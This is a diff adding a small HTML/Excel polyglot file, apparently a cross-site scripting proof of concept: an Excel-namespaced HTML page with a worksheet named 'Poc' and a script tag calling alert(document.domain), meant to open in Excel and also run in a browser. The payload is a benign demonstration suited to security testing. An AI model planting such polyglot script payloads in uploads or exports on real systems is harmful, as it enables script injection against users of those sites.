@@ -1,0 +1,6 @@
+<html xmlns:x="urn:schemas-microsoft-com:office:excel">
+<head><!--[if gte mso 9]><xml><x:ExcelWorkbook><x:ExcelWorksheets>
+<x:ExcelWorksheet><x:Name>Poc</x:Name></x:ExcelWorksheet>
+</x:ExcelWorksheets></x:ExcelWorkbook></xml><![endif]--></head>
+<body><table><tr><td>opens in Excel AND renders in browser</td></tr></table>
+<script>alert(document.domain)</script></body></html>
